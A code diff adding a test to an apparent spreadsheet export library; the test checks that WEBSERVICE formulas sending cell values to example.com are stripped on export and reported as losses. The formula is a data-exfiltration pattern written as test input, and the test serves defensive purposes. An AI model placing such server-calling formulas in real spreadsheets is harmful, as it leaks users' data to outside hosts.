@@ -118,6 +118,16 @@ describe('values and formulas', () => {
     expect(after[1]).toEqual(before[1]);
   });
 
+  it('writes the values of formulas that would connect to a server, filled down or not', async () => {
+    const doc = book(
+      Array.from({ length: 4 }, (_, r) => [`${r}`, `=WEBSERVICE("https://example.com/?"&A${r + 1})`]),
+    );
+    const { back, losses, part } = await trip(doc);
+    expect(descendants(part('xl/worksheets/sheet1.xml'), 'f')).toEqual([]);
+    expect([back.input('B1'), back.input('B4')]).toEqual(['=#NAME?', '=#NAME?']);
+    expect(losses).toEqual(['formula: 4 at Data!B1']);
+  });
+
   it('keeps an array formula with the range it fills', async () => {
     const doc = book([
       ['c', '=SORT(A1:A3)', '=IFERROR(A1,"-")'],
